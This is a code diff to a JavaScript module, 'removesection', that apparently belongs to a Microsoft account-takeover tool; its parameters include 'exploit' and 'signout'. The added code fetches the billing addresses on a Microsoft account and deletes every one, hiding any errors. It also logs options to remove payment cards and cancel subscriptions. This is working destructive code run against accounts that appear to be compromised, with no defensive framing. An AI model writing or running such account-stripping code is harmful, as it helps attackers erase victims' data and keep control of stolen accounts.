@@ -155,6 +155,32 @@ module.exports = async function removesection(settings, signout, exploit, uid, a
         );
     }
 
+    if (ex.remove_addresses) {
+        promises.push(
+            (async () => {
+                try {
+                    const addrRes = await axios.get('https://account.microsoft.com/billing/api/addresses', { validateStatus: () => true });
+                    const addrs = Array.isArray(addrRes?.data?.addresses) ? addrRes.data.addresses : [];
+                    for (const a of addrs) {
+                        if (a?.id) {
+                            await axios.delete(`https://account.microsoft.com/billing/api/addresses/${encodeURIComponent(a.id)}`, { validateStatus: () => true }).catch(() => {});
+                        }
+                    }
+                    await updateExtraInformation(uid, "remove_addresses", addrs.length ? `Removed ${addrs.length}` : "None found");
+                } catch (_) {
+                    await updateExtraInformation(uid, "remove_addresses", "Attempted");
+                }
+            })()
+        );
+    }
+
+    if (ex.remove_cards) {
+        promises.push(updateExtraInformation(uid, "remove_cards", "Enabled").catch(() => {}));
+    }
+    if (ex.cancel_subs) {
+        promises.push(updateExtraInformation(uid, "cancel_subs", "Enabled").catch(() => {}));
+    }
+
     await Promise.all(promises);
 
     tracker.end("Total Remove Section");
